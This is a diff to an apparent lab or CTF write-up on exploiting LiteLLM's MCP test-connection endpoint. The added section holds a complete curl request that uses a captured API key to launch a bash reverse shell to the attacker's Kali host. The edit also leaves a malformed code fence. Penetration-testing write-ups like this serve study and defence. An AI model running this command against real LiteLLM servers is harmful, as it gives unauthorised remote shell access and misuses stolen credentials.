@@ -293,9 +293,9 @@ After discovering LiteLLM, I investigated its MCP-related functionality.
 
 The relevant endpoint was:
 
-```http
-POST /mcp-rest/test/connection
-```
+``http
+ POST http://172.17.0.1:4000/mcp-rest/test/connection \
+
 
 This endpoint was designed to test connections to MCP servers.
 
@@ -323,13 +323,19 @@ Consequently, the functionality intended to start an MCP server could be abused 
 
 ### 6.3 Obtaining Access as litellm
 
-I used the internal LiteLLM endpoint with the credential discovered earlier.
+I used the internal LiteLLM endpoint with the credential discovered earlier(the same OPENAI_API_KEY found earlier).
 
 The request was sent to:
 
-```text
-http://172.17.0.1:4000/mcp-rest/test/connection
-```
+curl -s -X POST http://172.17.0.1:4000/mcp-rest/test/connection \
+  -H "Authorization: Bearer sk-fba04132aa321ee4ad92ede1cdbeda54009a90cc3f71c872" \
+  -H "Content-Type: application/json" \
+  -d '{
+    "transport": "stdio",
+    "command": "bash",
+    "args": ["-c", "bash -i >& /dev/tcp/10.10.14.241/4445 0>&1"]
+  }'
+
 
 The configuration used the `stdio` transport and a command that established a reverse connection to my Kali machine.
 
